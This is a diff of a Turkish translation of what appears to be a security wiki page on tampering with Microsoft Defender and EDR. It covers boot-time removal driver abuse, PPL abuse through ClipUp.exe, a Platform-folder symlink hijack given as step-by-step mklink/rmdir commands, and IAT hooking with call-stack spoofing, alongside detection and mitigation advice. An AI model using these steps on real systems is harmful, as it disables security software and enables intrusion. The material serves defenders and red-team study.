+`Start=0` kullanılamaz; çünkü BTR, depolama yığını ve `SystemRoot` bağlantısı hazır olmadan `DriverEntry` içinden dosya G/Ç işlemleri gerçekleştirir. Bunun yerine `Start=1` ve yüksek öncelikli `Boot Bus Extender` grubu, 1. Aşamada çalışır: NTFS kullanılabilir durumdadır, ancak sistem başlangıcında çalışan birçok güvenlik sürücüsü ve kullanıcı modu EDR hizmeti henüz başlatılmamıştır. `WdFilter` gibi önyükleme başlangıç filtreleri zaten yüklenmiş olabilir; ancak BTR, sonraki başlangıçtan önce bunların ikili dosyalarını veya hizmet yapılandırmalarını kaldırabilir ve SCM bunları başlatmadan önce hizmet yürütülebilir dosyalarını silebilir. ELAM bu açığı kapatmaz; çünkü BTR, önyükleme başlangıcı değerlendirmesinden sonra çalışır ve geçerli bir Microsoft imzası taşır.<sup>[[36]](#references)</sup>
 
-Birden fazla eylem tek işlemde yürütülür. PoC, sabit kodlanmış `\SystemRoot\Temp\BootClean.log` için Eylem 1'i başa ekler: BTR bu günlük dosyasını oluşturur, ardından kendi silme isteğini işleyerek boşaltılmadan önce dosyayı kaldırır. Bu, geride kalan kanıtı azaltır; geri bildirim `<random>.sys:<random>.dat` içine yazıldığında ise sürücü ve her iki akış birlikte kaldırılabilir.<sup>[[36]](#references)[[37]](#references)</sup>
+Birden fazla eylem tek bir işlemde yürütülür. PoC, sabit kodlanmış `\SystemRoot\Temp\BootClean.log` için Eylem 1'i başa ekler: BTR bu günlük dosyasını oluşturur, ardından kendi silme isteğini işleyip boşaltılmadan önce dosyayı kaldırır. Bu, kanıt miktarını azaltır; geri bildirimin `<random>.sys:<random>.dat` konumuna yerleştirilmesi ise sürücünün ve her iki akışın birlikte kaldırılmasına olanak tanır.<sup>[[36]](#references)[[37]](#references)</sup>
 
-### Yüksek sinyalli tespit korelasyonları
+### <span class="translation-source-anchor" id="high-signal-detection-correlations"></span>Yüksek sinyalli tespit korelasyonları
 
-Yalnızca imzaya dayalı kurallar ve Microsoft'un savunmasız sürücü engelleme listesi, BTR'nin amaçlanan işlevlerinin kötüye kullanılmasını önlemez. Meşru Defender soyunu rastgele bir başlatıcıdan ayırarak aşağıdaki davranış korelasyonlarını tercih edin.<sup>[[36]](#references)</sup>
+Yalnızca imzaya dayalı kurallar ve Microsoft'un savunmasız sürücü engelleme listesi, BTR'nin amaçlanan işlevlerinin kötüye kullanılmasını önlemez. Meşru Defender soyunu gelişigüzel bir başlatıcıdan ayırırken aşağıdaki davranışsal korelasyonları tercih edin.<sup>[[36]](#references)</sup>
 
-- **Sysmon 15:** `.sys:changelist` oluşturulması, BTR hazırlama işlemlerinin tümünde görülür. Aynı `.sys` dosyasına eklenmiş bir `.dat` ADS'si özellikle şüphelidir; çünkü meşru Defender, geri bildirimi genellikle `C:\ProgramData\Microsoft\Windows Defender\Scans\RebootActions\` altına yazar.
-- **System 7045 olmadan Sysmon 12/13:** `Args=...:changelist` ve `Group=Boot Bus Extender` içeren `HKLM\SYSTEM\CurrentControlSet\Services\<random>` kayıt defteri anahtarının doğrudan oluşturulmasını ve buna karşılık gelen bir SCM kurulum olayının bulunmamasını ilişkilendirin.
-- **Sysmon 6 -> 23:** Defender dışı bilinen bir soydan yüklenen BTR sürücüsünü, özellikle güvenlik ikili dosyaları için, ardından gelen ve `System`/PID 4'e atfedilen dosya silme işlemiyle ilişkilendirin.
-- **Sysmon 11 -> 23:** `System`/PID 4 tarafından `\SystemRoot\Temp\BootClean.log` dosyasının kısa süre içinde oluşturulup silinmesi durumunda uyarı verin.
-- `SeLoadDriverPrivilege` atamasını/etkinleştirilmesini kısıtlayın ve denetleyin; bir güvenlik aracı sürücüsü `cmd.exe`, PowerShell veya bilinmeyen bir işlem tarafından hazırlandığında yalnızca Microsoft imzası yeterli güvence sağlamaz.
+- **Sysmon 15:** `.sys:changelist` oluşturulması, BTR hazırlama işlemlerinin tümünde görülür. Aynı `.sys` dosyasına eklenmiş bir `.dat` ADS'si özellikle şüphelidir; çünkü Defender genellikle geri bildirimi `C:\ProgramData\Microsoft\Windows Defender\Scans\RebootActions\` altına yerleştirir.
+- **Sistem 7045 olmadan Sysmon 12/13:** `Args=...:changelist` ve `Group=Boot Bus Extender` içeren `HKLM\SYSTEM\CurrentControlSet\Services\<random>` öğesinin doğrudan oluşturulmasını, eşleşen bir SCM yükleme olayı olmamasıyla ilişkilendirin.
+- **Sysmon 6 -> 23:** Bilinen bir BTR sürücüsünün Defender dışı bir soydan yüklenmesini ve ardından özellikle güvenlik ikili dosyalarında `System`/PID 4'e atfedilen dosya silinmesini ilişkilendirin.
+- **Sysmon 11 -> 23:** `\SystemRoot\Temp\BootClean.log` dosyasının `System`/PID 4 tarafından kısa süre içinde oluşturulup silinmesini uyarı olarak bildirin.
+- `SeLoadDriverPrivilege` atamasını/etkinleştirilmesini kısıtlayın ve denetleyin; bir güvenlik aracı sürücüsü `cmd.exe`, PowerShell veya bilinmeyen bir işlem tarafından hazırlanmışsa yalnızca Microsoft imzası güven için yeterli değildir.
 
-## LOLBIN'lerle AV/EDR'ye Müdahale Etmek İçin Protected Process Light (PPL) Kötüye Kullanımı
+## <span class="translation-source-anchor" id="lolbinlerle-avedrye-müdahale-etmek-için-protected-process-light-ppl-kötüye-kullanımı"></span><span class="translation-source-anchor" id="abusing-protected-process-light-ppl-to-tamper-avedr-with-lolbins"></span>LOLBIN'lerle AV/EDR'ye Müdahale Etmek İçin Protected Process Light (PPL) Özelliğini Kötüye Kullanma
 
-Protected Process Light (PPL), yalnızca eşit veya daha yüksek korumalı işlemlerin birbirlerine müdahale edebilmesini sağlayan bir imzalayan/düzey hiyerarşisi uygular. Saldırgan olarak, PPL etkin bir ikili dosyayı meşru biçimde başlatabiliyor ve bağımsız değişkenlerini kontrol edebiliyorsanız, zararsız işlevleri (ör. günlük kaydı) AV/EDR'nin kullandığı korumalı dizinlere karşı kısıtlı, PPL destekli bir yazma ilkel işlemine dönüştürebilirsiniz.<sup>[[16]](#references)[[17]](#references)[[18]](#references)[[19]](#references)[[20]](#references)</sup>
+Protected Process Light (PPL), yalnızca eşit veya daha yüksek koruma düzeyindeki süreçlerin birbirlerine müdahale edebilmesini sağlayan bir imzalayan/düzey hiyerarşisi uygular. Saldırgan açısından, PPL etkin bir ikili dosyayı meşru biçimde başlatabilir ve bağımsız değişkenlerini denetleyebilirseniz, günlük kaydı gibi zararsız işlevleri kısıtlı bir AV/EDR tarafından kullanılan korumalı dizinlere yazmak için PPL destekli bir ilkel.<sup>[[16]](#references)[[17]](#references)[[18]](#references)[[19]](#references)[[20]](#references)</sup>
 
-Bir işlemin PPL olarak çalışmasını sağlayanlar
+Bir sürecin PPL olarak çalışmasını sağlayanlar
 - Hedef EXE (ve yüklenen tüm DLL'ler), PPL'yi destekleyen bir EKU ile imzalanmış olmalıdır.
-- İşlem, şu bayraklarla CreateProcess kullanılarak oluşturulmalıdır: `EXTENDED_STARTUPINFO_PRESENT | CREATE_PROTECTED_PROCESS`.
-- İkili dosyanın imzalayanıyla eşleşen uyumlu bir koruma düzeyi istenmelidir (ör. kötü amaçlı yazılımdan koruma imzalayanları için `PROTECTION_LEVEL_ANTIMALWARE_LIGHT`, Windows imzalayanları için `PROTECTION_LEVEL_WINDOWS`). Yanlış düzeylerle işlem oluşturma başarısız olur.
+- Süreç, şu bayraklarla CreateProcess kullanılarak oluşturulmalıdır: `EXTENDED_STARTUPINFO_PRESENT | CREATE_PROTECTED_PROCESS`.
+- İkili dosyanın imzalayanıyla eşleşen uyumlu bir koruma düzeyi istenmelidir (ör. kötü amaçlı yazılımlara karşı koruma imzalayanları için `PROTECTION_LEVEL_ANTIMALWARE_LIGHT`, Windows imzalayanları için `PROTECTION_LEVEL_WINDOWS`). Yanlış düzeyler oluşturma işleminin başarısız olmasına neden olur.
 
-PP/PPL ve LSASS korumasına ilişkin daha genel bir giriş için ayrıca buraya bakın:
+PP/PPL ve LSASS korumasına ilişkin daha kapsamlı bir giriş için buraya da bakın:
 
 {{#ref}}
 stealing-credentials/credentials-protections.md
 {{#endref}}
 
 Başlatıcı araçları
-- Açık kaynaklı yardımcı araç: CreateProcessAsPPL (koruma düzeyini seçer ve bağımsız değişkenleri hedef EXE'ye iletir):
+- Açık kaynaklı yardımcı: CreateProcessAsPPL (koruma düzeyini seçer ve bağımsız değişkenleri hedef EXE'ye iletir):
   - [https://github.com/2x7EQ13/CreateProcessAsPPL](https://github.com/2x7EQ13/CreateProcessAsPPL)<sup>[[19]](#references)</sup>
 - Kullanım kalıbı:
 
@@ -1133,111 +1133,111 @@ CreateProcessAsPPL.exe 1 C:\Windows\System32\ClipUp.exe <args>
 CreateProcessAsPPL.exe 3 <anti-malware-signed-exe> <args>
 ```
 
-LOLBIN primitive: ClipUp.exe
-- İmzalı sistem ikilisi `C:\Windows\System32\ClipUp.exe` kendi işlemini başlatır ve çağıranın belirttiği yola bir log dosyası yazmak için parametre kabul eder.
-- PPL işlemi olarak başlatıldığında dosya yazma işlemi PPL desteğiyle gerçekleşir.
+LOLBIN ilkeli: ClipUp.exe
+- İmzalı sistem ikilisi `C:\Windows\System32\ClipUp.exe` kendi işlemini başlatır ve çağıranın belirttiği bir yola günlük dosyası yazmak için bir parametre kabul eder.
+- PPL işlemi olarak başlatıldığında dosya yazma işlemi PPL koruması altında gerçekleşir.
 - ClipUp, boşluk içeren yolları ayrıştıramaz; normalde korunan konumları belirtmek için 8.3 kısa yollarını kullanın.
 
 8.3 kısa yol yardımcıları
 - Kısa adları listeleyin: Her üst dizinde `dir /x` komutunu çalıştırın.
-- cmd'de kısa yolu elde edin: `for %A in ("C:\ProgramData\Microsoft\Windows Defender\Platform") do @echo %~sA`
+- cmd'de kısa yolu türetin: `for %A in ("C:\ProgramData\Microsoft\Windows Defender\Platform") do @echo %~sA`
 
-Abuse chain (soyut)
-1) PPL özellikli LOLBIN'i (ClipUp) bir başlatıcı (ör. CreateProcessAsPPL) kullanarak `CREATE_PROTECTED_PROCESS` ile başlatın.
-2) Korunan bir AV dizininde (ör. Defender Platform) dosya oluşturmayı zorlamak için ClipUp log yolu parametresini belirtin. Gerekirse 8.3 kısa adlarını kullanın.
-3) Hedef ikili, AV çalışırken normalde açık veya kilitli durumdaysa (ör. MsMpEng.exe), AV başlamadan önce, önyüklemenin başında yazma işlemini zamanlayın. Daha önce çalışacağı güvenilir bir otomatik başlatma hizmeti yükleyin. Önyükleme sırasını Process Monitor ile doğrulayın (önyükleme günlüğü).
-4) Yeniden başlatıldığında PPL destekli yazma işlemi, AV ikililerini kilitlemeden önce gerçekleşir; böylece hedef dosya bozulur ve AV'nin başlaması engellenir.
+İstismar zinciri (soyut)
+1) PPL özellikli LOLBIN'i (ClipUp), bir başlatıcı (ör. CreateProcessAsPPL) kullanarak `CREATE_PROTECTED_PROCESS` ile başlatın.
+2) Korumalı bir AV dizininde (ör. Defender Platform) dosya oluşturulmasını sağlamak için ClipUp günlük yolu bağımsız değişkenini iletin. Gerekirse 8.3 kısa adlarını kullanın.
+3) Hedef ikili dosya çalışırken AV tarafından normalde açık/kilitli tutuluyorsa (ör. MsMpEng.exe), yazma işlemini AV başlamadan önce, önyükleme sırasında gerçekleştirmek üzere daha önce ve güvenilir biçimde çalışan bir otomatik başlatma hizmeti yükleyin. Önyükleme sırasını Process Monitor ile doğrulayın (önyükleme günlüğü).
+4) Yeniden başlatmanın ardından, PPL koruması altındaki yazma işlemi AV ikili dosyalarını kilitlemeden önce gerçekleşir; böylece hedef dosya bozulur ve başlangıç engellenir.
 
-Örnek kullanım (güvenlik amacıyla yollar gizlenmiş/kısaltılmıştır):
+Örnek çağrı (güvenlik için yollar gizlenmiş/kısaltılmıştır):
 
 ```text
 # Run ClipUp as PPL at Windows signer level (1) and point its log to a protected folder using 8.3 names
 CreateProcessAsPPL.exe 1 C:\Windows\System32\ClipUp.exe -ppl C:\PROGRA~3\MICROS~1\WINDOW~1\Platform\<ver>\samplew.dll
 ```
 
-Notes and constraints
-- ClipUp'ın yazdığı içeriği yerleştirme dışında kontrol edemezsiniz; bu primitive, içeriği hassas biçimde enjekte etmekten ziyade bozulma için uygundur.
-- Bir hizmeti yüklemek/başlatmak ve yeniden başlatma fırsatından yararlanmak için yerel admin/SYSTEM gerekir.
-- Zamanlama kritiktir: hedef açık olmamalıdır; açılış sırasında çalıştırma dosya kilitlerini önler.
+Notlar ve kısıtlamalar
+- ClipUp'ın yazdığı içeriği, konumlandırma dışında denetleyemezsiniz; bu ilkel, içeriği hassas biçimde yerleştirmekten ziyade bozma amacıyla uygundur.
+- Bir hizmeti yüklemek/başlatmak için yerel yönetici/SYSTEM yetkisi ve yeniden başlatma aralığı gerekir.
+- Zamanlama kritik önem taşır: hedef dosya açık olmamalıdır; önyükleme sırasında çalıştırmak dosya kilitlerini önler.
 
-Detections
-- Özellikle standart olmayan başlatıcılar tarafından başlatılan `ClipUp.exe` işlemlerinin, açılış civarında alışılmadık argümanlarla oluşturulması.
-- Şüpheli ikili dosyaları otomatik başlatacak şekilde yapılandırılmış yeni hizmetler ve Defender/AV'den önce tutarlı biçimde başlatılmaları. Defender başlangıç hatalarından önce hizmet oluşturma/değiştirme işlemlerini araştırın.
-- Defender ikili dosyalarında/Platform dizinlerinde dosya bütünlüğü izleme; korumalı işlem bayrakları taşıyan işlemler tarafından beklenmedik dosya oluşturma/değiştirme.
-- ETW/EDR telemetrisi: `CREATE_PROTECTED_PROCESS` ile oluşturulan işlemleri ve AV dışı ikili dosyaların anormal PPL düzeyi kullanımını inceleyin.
+Tespitler
+- Özellikle standart dışı başlatıcılar tarafından üst işlem olarak başlatıldığında ve önyükleme sırasında, `ClipUp.exe` işleminin olağandışı bağımsız değişkenlerle oluşturulması.
+- Şüpheli ikili dosyaları otomatik başlatacak ve Defender/AV'den önce düzenli olarak başlayacak şekilde yapılandırılmış yeni hizmetler. Defender'ın başlatılamamasından önceki hizmet oluşturma/değiştirme işlemlerini araştırın.
+- Defender ikili dosyaları/Platform dizinleri üzerinde dosya bütünlüğü izleme; korumalı işlem bayraklarına sahip işlemlerin beklenmeyen dosya oluşturma/değiştirme işlemleri.
+- ETW/EDR telemetrisi: `CREATE_PROTECTED_PROCESS` ile oluşturulan işlemleri ve AV dışı ikililerin anormal PPL düzeyi kullanımını arayın.
 
-Mitigations
-- WDAC/Code Integrity: hangi imzalı ikili dosyaların PPL olarak ve hangi üst süreçler tarafından çalıştırılabileceğini kısıtlayın; ClipUp'ın meşru bağlamlar dışında çağrılmasını engelleyin.
-- Hizmet yönetimi: otomatik başlatılan hizmetlerin oluşturulmasını/değiştirilmesini kısıtlayın ve başlatma sırası manipülasyonunu izleyin.
-- Defender tamper protection ve erken başlatma korumalarının etkin olduğundan emin olun; ikili dosya bozulmasına işaret eden başlangıç hatalarını araştırın.
-- Ortamınızla uyumluysa, güvenlik araçlarını barındıran birimlerde 8.3 kısa ad üretimini devre dışı bırakmayı değerlendirin (iyice test edin).
+Azaltıcı önlemler
+- WDAC/Kod Bütünlüğü: PPL olarak hangi imzalı ikili dosyaların ve hangi üst süreçlerin altında çalışabileceğini kısıtlayın; ClipUp'ın meşru bağlamlar dışındaki çağrılarını engelleyin.
+- Hizmet güvenliği: otomatik başlatılan hizmetlerin oluşturulmasını/değiştirilmesini kısıtlayın ve başlatma sırası manipülasyonunu izleyin.
+- Defender kurcalama korumasının ve erken başlatma korumalarının etkin olduğundan emin olun; ikili dosya bozulmasına işaret eden başlangıç hatalarını araştırın.
+- Ortamınızla uyumluysa, güvenlik araçlarının bulunduğu birimlerde 8.3 kısa ad oluşturmayı devre dışı bırakmayı değerlendirin (kapsamlı biçimde test edin).
 
-## Platform Sürüm Klasörü Symlink Hijack'i Yoluyla Microsoft Defender'ı Sabote Etme
+## <span class="translation-source-anchor" id="platform-sürüm-klasörü-symlink-hijacki-yoluyla-microsoft-defenderı-sabote-etme"></span><span class="translation-source-anchor" id="tampering-microsoft-defender-via-platform-version-folder-symlink-hijack"></span>Platform Sürüm Klasörü Sembolik Bağlantı Ele Geçirmesiyle Microsoft Defender'a Müdahale Etme
 
-Windows Defender, çalışacağı platformu aşağıdaki konumun altındaki alt klasörleri listeleyerek seçer:
+Windows Defender, çalışacağı platformu şu konumun altındaki alt klasörleri listeleyerek seçer:
 - `C:\ProgramData\Microsoft\Windows Defender\Platform\`
 
-Sözlüksel olarak en yüksek sürüm dizgesine sahip alt klasörü (ör. `4.18.25070.5-0`) seçer ve ardından Defender hizmet süreçlerini buradan başlatır (hizmet/kayıt defteri yollarını buna göre günceller). Bu seçim, dizin sembolik bağlantıları da dahil olmak üzere dizin girdilerine güvenir. Bir yönetici, Defender'ı saldırganın yazabildiği bir yola yönlendirmek ve DLL sideloading veya hizmet kesintisi sağlamak için bundan yararlanabilir.<sup>[[21]](#references)[[22]](#references)</sup>
+Sözlüksel olarak en yüksek sürüm dizesine sahip alt klasörü (ör. `4.18.25070.5-0`) seçer ve ardından Defender hizmet süreçlerini buradan başlatır (hizmet/kayıt defteri yollarını buna göre günceller). Bu seçim, dizin yeniden ayrıştırma noktaları (sembolik bağlantılar) dâhil olmak üzere dizin girdilerine güvenir. Bir yönetici bundan yararlanarak Defender'ı saldırganın yazabildiği bir yola yönlendirebilir ve DLL yan yüklemesi yapabilir veya hizmetin çalışmasını aksatabilir.<sup>[[21]](#references)[[22]](#references)</sup>
 
-Preconditions
-- Yerel Administrator (Platform klasörü altında dizin/sembolik bağlantı oluşturmak için gerekir)
-- Yeniden başlatma veya Defender platformunun yeniden seçilmesini tetikleme olanağı (açılışta hizmetin yeniden başlatılması)
-- Yalnızca yerleşik araçlar gerekir (`mklink`)
+Ön koşullar
+- Yerel Yönetici (Platform klasörü altında dizin/sembolik bağlantı oluşturmak için gerekir)
+- Yeniden başlatma veya Defender platformunun yeniden seçilmesini tetikleme olanağı (açılışta hizmet yeniden başlatılır)
+- Yalnızca yerleşik araçlar gerekir (mklink)
 
-Why it works
-- Defender kendi klasörlerine yazmayı engeller; ancak platform seçimi dizin girdilerine güvenir ve hedefin korumalı/güvenilir bir yola çözümlendiğini doğrulamadan sözlüksel olarak en yüksek sürümü seçer.
+Neden işe yarıyor?
+- Defender kendi klasörlerine yazılmasını engeller; ancak platform seçimi dizin girdilerine güvenir ve hedefin korunan/güvenilir bir yola çözümlendiğini doğrulamadan sözlüksel olarak en yüksek sürümü seçer.
 
-Step-by-step (example)
-1) Mevcut platform klasörünün yazılabilir bir kopyasını hazırlayın; ör. `C:\TMP\AV`:
+Adım adım (örnek)
+1) Geçerli platform klasörünün yazılabilir bir kopyasını hazırlayın; ör. `C:\TMP\AV`:
 ```cmd
 set SRC="C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.25070.5-0"
 set DST="C:\TMP\AV"
 robocopy %SRC% %DST% /MIR
 ```
-2) Platform içinde, klasörünüzü gösteren daha yüksek sürümlü bir dizin symlink'i oluşturun:
+2) Platform klasörünün içinde, klasörünüzü gösteren daha yüksek sürümlü bir dizin sembolik bağlantısı oluşturun:
 ```cmd
 mklink /D "C:\ProgramData\Microsoft\Windows Defender\Platform\5.18.25070.5-0" "C:\TMP\AV"
 ```
-3) Tetikleyici seçimi (yeniden başlatma önerilir):
+3) Seçimi tetikleyin (yeniden başlatma önerilir):
 ```cmd
 shutdown /r /t 0
 ```
-4) MsMpEng.exe (WinDefend) işleminin yönlendirilen yoldan çalıştığını doğrulayın:
+4) MsMpEng.exe'nin (WinDefend) yönlendirilen yoldan çalıştığını doğrulayın:
 ```powershell
 Get-Process MsMpEng | Select-Object Id,Path
 # or
 wmic process where name='MsMpEng.exe' get ProcessId,ExecutablePath
 ```
-Yeni işlem yolunun `C:\TMP\AV\` altında olduğunu ve hizmet yapılandırmasının/kayıt defterinin bu konumu gösterdiğini görmelisiniz.
+Yeni süreç yolunun `C:\TMP\AV\` altında olduğunu ve hizmet yapılandırması/kayıt defterinin bu konumu yansıttığını görmeniz gerekir.
 
-Post-exploitation seçenekleri
-- DLL sideloading/code execution: Defender’ın işlemlerinde kod yürütmek için Defender’ın uygulama dizininden yüklediği DLL’leri bırakın/değiştirin. Yukarıdaki bölüme bakın: [DLL Sideloading & Proxying](#dll-sideloading--proxying).
-- Hizmeti durdurma/hizmet reddi: Sonraki başlatmada yapılandırılmış yolun çözümlenmemesi ve Defender’ın başlatılamaması için sürüm symlink’ini kaldırın:
+İstismar sonrası seçenekler
+- DLL yan yükleme/kod yürütme: Defender'ın uygulama dizininden yüklediği DLL'leri bırakarak/değiştirerek Defender süreçlerinde kod yürütün. Yukarıdaki bölüme bakın: [DLL Yan Yükleme ve Proxy Kullanımı](#dll-sideloading--proxying).
+- Hizmetin durdurulması/engellenmesi: Sürüm sembolik bağlantısını kaldırın; böylece sonraki başlatmada yapılandırılmış yol çözümlenemez ve Defender başlatılamaz:
 ```cmd
 rmdir "C:\ProgramData\Microsoft\Windows Defender\Platform\5.18.25070.5-0"
 ```
 
 > [!TIP]
-> Bu tekniğin tek başına yetki yükseltme sağlamadığını unutmayın; yönetici hakları gerektirir.
+> Bu tekniğin tek başına ayrıcalık yükseltme sağlamadığını; yönetici hakları gerektirdiğini unutmayın.
 
-## PIC ile API/IAT Hooking + Call-Stack Spoofing (Crystal Kit tarzı)
+## <span class="translation-source-anchor" id="pic-ile-apiiat-hooking--call-stack-spoofing-crystal-kit-tarzı"></span><span class="translation-source-anchor" id="apiiat-hooking--call-stack-spoofing-with-pic-crystal-kit-style"></span>PIC ile API/IAT Kancalama + Çağrı Yığını Sahteciliği (Crystal Kit tarzı)
 
-Red team'ler runtime evasion işlemlerini C2 implantından çıkarıp hedef modülün içine taşıyabilir. Bunun için modülün Import Address Table'ını (IAT) hook'layıp seçilen API'leri saldırganın kontrolündeki, konumdan bağımsız koda (PIC) yönlendirirler. Bu yaklaşım, evasion'ı birçok kitin sunduğu sınırlı API yüzeyinin (ör. CreateProcessA) ötesine taşır ve aynı korumaları BOF'lara ve post-exploitation DLL'lerine de genişletir.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+Kırmızı ekipler, çalışma zamanı kaçınma mekanizmalarını C2 implantından çıkarıp hedef modülün içine taşıyabilir; bunun için modülün İçeri Aktarma Adres Tablosu'na (IAT) kanca takar ve seçili API'leri saldırganın denetimindeki konumdan bağımsız koda (PIC) yönlendirir. Bu yaklaşım, kaçınma yöntemlerini birçok kitin sunduğu sınırlı API kümesinin (ör. CreateProcessA) ötesine taşır ve aynı korumaları BOF'lara ve istismar sonrası DLL'lere de genişletir.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
 
 Üst düzey yaklaşım
-- Reflective loader kullanarak hedef modülün yanına bir PIC blob'u yerleştirin (başına eklenmiş veya eşlik eden). PIC kendi kendine yeterli ve konumdan bağımsız olmalıdır.
-- Host DLL yüklenirken IMAGE_IMPORT_DESCRIPTOR'ında gezinip hedeflenen import'ların (ör. CreateProcessA/W, CreateThread, LoadLibraryA/W, VirtualAlloc) IAT girişlerini ince PIC wrapper'larına yönlendirin.
-- Her PIC wrapper'ı gerçek API adresine tail-call yapmadan önce evasion işlemlerini gerçekleştirir. Yaygın evasion yöntemleri şunlardır:
-  - Çağrı sırasında belleği maskeleme/maskeyi kaldırma (ör. beacon bölgelerini şifreleme, RWX→RX, sayfa adlarını/izinlerini değiştirme), ardından çağrı sonrasında eski hâline döndürme.
-  - Call-stack spoofing: zararsız görünen bir stack oluşturup hedef API'ye geçiş yaparak call-stack analizinin beklenen frame'leri çözümlemesini sağlama.<sup>[[9]](#references)</sup>
-- Uyumluluk için, bir Aggressor script'inin (veya eşdeğerinin) Beacon, BOF'lar ve post-ex DLL'ler için hangi API'lerin hook'lanacağını kaydedebilmesini sağlayan bir arayüz dışa aktarın.
+- Bir yansıtmalı yükleyici (başa eklenmiş veya eşlikçi) kullanarak hedef modülün yanına bir PIC blob'u yerleştirin. PIC kendi kendine yeterli ve konumdan bağımsız olmalıdır.
+- Ana bilgisayar DLL'i yüklenirken IMAGE_IMPORT_DESCRIPTOR yapısını tarayın ve hedeflenen içeri aktarmaların (ör. CreateProcessA/W, CreateThread, LoadLibraryA/W, VirtualAlloc) IAT girdilerini ince PIC sarmalayıcılara yönlendirecek şekilde yamalayın.
+- Her PIC sarmalayıcısı, gerçek API adresine son çağrıyı yapmadan önce kaçınma işlemlerini yürütür. Yaygın kaçınma yöntemleri şunlardır:
+  - Çağrı öncesinde belleği maskeleme/maskelemeyi kaldırma (ör. işaretçi bölgelerini şifreleme, RWX→RX, sayfa adlarını/izinlerini değiştirme), ardından çağrı sonrasında eski hâline döndürme.
+  - Çağrı yığını sahteciliği: Zararsız görünen bir yığın oluşturun ve hedef API'ye geçiş yapın; böylece çağrı yığını analizi beklenen çerçeveleri çözümler.<sup>[[9]](#references)</sup>
+- Uyumluluk için bir arayüz dışa aktarın; böylece bir Aggressor betiği (veya eşdeğeri), Beacon, BOF'lar ve istismar sonrası DLL'ler için hangi API'lere kanca takılacağını kaydedebilir.
 
-Burada neden IAT hooking kullanılıyor?
-- Hook'lanan import'u kullanan her kodla çalışır; araç kodunu değiştirmek veya belirli API'leri proxy'lemesi için Beacon'a güvenmek gerekmez.
-- Post-ex DLL'lerini kapsar: LoadLibrary*'ı hook'lamak, modül yüklemelerini (ör. System.Management.Automation.dll, clr.dll) yakalayıp bu modüllerin API çağrılarına aynı maskeleme/stack evasion yöntemlerini uygulamanızı sağlar.
-- CreateProcessA/W'yi wrapper'layarak call-stack tabanlı tespitlere karşı process-spawning post-ex komutlarının güvenilir biçimde kullanılmasını sağlar.
+Burada neden IAT kancalama kullanılıyor?
+- Kancalanan içeri aktarmayı kullanan her türlü kodda çalışır; araç kodunu değiştirmeyi veya belirli API'leri aracı olarak kullanması için Beacon'a güvenmeyi gerektirmez.
+- İstismar sonrası DLL'leri kapsar: LoadLibrary* kancalanarak modül yüklemeleri (ör. System.Management.Automation.dll, clr.dll) yakalanabilir ve bu modüllerin API çağrılarına aynı maskeleme/yığın kaçınma yöntemi uygulanabilir.
+- CreateProcessA/W'yi sarmalayarak, çağrı yığınına dayalı tespitlere karşı süreç başlatan istismar sonrası komutların güvenilir biçimde kullanılmasını sağlar.
 
-Minimal IAT hook taslağı (x64 C/C++ sözde kodu)
+Asgari IAT kancası taslağı (x64 C/C++ sözde kodu)
 ```c
 // For each IMAGE_IMPORT_DESCRIPTOR
 //  For each thunk in the IAT
@@ -1245,126 +1245,126 @@ Minimal IAT hook taslağı (x64 C/C++ sözde kodu)
 //       WriteProcessMemory(local): IAT[idx] = (ULONG_PTR)Pic_CreateProcessA_Wrapper;
 // Wrapper performs: mask(); stack_spoof_call(real_CreateProcessA, args...); unmask();
 ```
-Notes
-- Patch’i relocations/ASLR sonrasında ve import ilk kez kullanılmadan önce uygulayın. TitanLdr/AceLdr gibi reflective loader’lar, yüklenen modülün DllMain’i sırasında hooking yapıldığını gösterir.
-- Wrapper’ları küçük ve PIC-safe tutun; gerçek API’yi patch’lemeden önce yakaladığınız özgün IAT değerinden veya LdrGetProcedureAddress üzerinden çözümleyin.
-- PIC için RW → RX geçişleri kullanın ve writable+executable sayfalar bırakmaktan kaçının.
+Notlar
+- Yamayı yeniden yer değiştirmeler/ASLR sonrasında ve içeri aktarma ilk kez kullanılmadan önce uygulayın. TitanLdr/AceLdr gibi yansıtmalı yükleyiciler, yüklenen modülün DllMain'i sırasında kancalama örnekleri sunar.
+- Sarmalayıcıları küçük ve PIC ile uyumlu tutun; yamalamadan önce yakaladığınız özgün IAT değerini kullanarak veya LdrGetProcedureAddress üzerinden gerçek API'yi çözümleyin.
+- PIC için RW → RX geçişleri kullanın ve yazılabilir+yürütülebilir sayfaları açık bırakmaktan kaçının.
 
-Call‑stack spoofing stub
-- Draugr tarzı PIC stub’ları sahte bir çağrı zinciri (zararsız modüllerdeki return address’ler) oluşturur ve ardından gerçek API’ye geçiş yapar.
-- Bu, Beacon/BOF’lardan hassas API’lere giden canonical stack’leri bekleyen tespitleri etkisiz kılar.
-- API prologue’una girmeden önce beklenen frame’lerin içine yerleşmek için stack cutting/stack stitching teknikleriyle birlikte kullanın.
+Çağrı yığını sahteciliği taslağı
+- Draugr tarzı PIC taslakları sahte bir çağrı zinciri oluşturur (zararsız modüllerdeki dönüş adresleri) ve ardından gerçek API'ye geçiş yapar.
+- Bu, Beacon/BOF'lardan hassas API'lere yapılan çağrılarda kanonik yığınlar bekleyen tespitleri etkisiz kılar.
+- API önsözünden önce beklenen çerçevelere girmek için yığın kesme/yığın dikme teknikleriyle birlikte kullanın.
 
 Operasyonel entegrasyon
-- PIC ve hook’ların DLL yüklendiğinde otomatik olarak başlatılması için reflective loader’ı post-ex DLL’lerin başına ekleyin.
-- Beacon ve BOF’ların kod değişikliği olmadan aynı evasion yolundan şeffaf biçimde yararlanması için bir Aggressor script ile hedef API’leri kaydedin.
+- PIC ve kancaların DLL yüklenirken otomatik olarak başlatılması için yansıtmalı yükleyiciyi post-ex DLL'lerin başına ekleyin.
+- Hedef API'leri kaydetmek için bir Aggressor betiği kullanın; böylece Beacon ve BOF'lar kod değişikliği olmadan aynı kaçınma yolundan şeffaf biçimde yararlanır.
 
-Tespit/DFIR konuları
-- IAT integrity: non-image (heap/anon) adreslerine çözümlenen girdiler; import pointer’larının periyodik olarak doğrulanması.
-- Stack anomalies: yüklü image’lere ait olmayan return address’ler; non-image PIC’e ani geçişler; tutarsız RtlUserThreadStart ancestry.
-- Loader telemetry: süreç içinden IAT’ye yazmalar, import thunk’larını değiştiren erken DllMain etkinliği, yükleme sırasında oluşturulan beklenmedik RX bölgeleri.
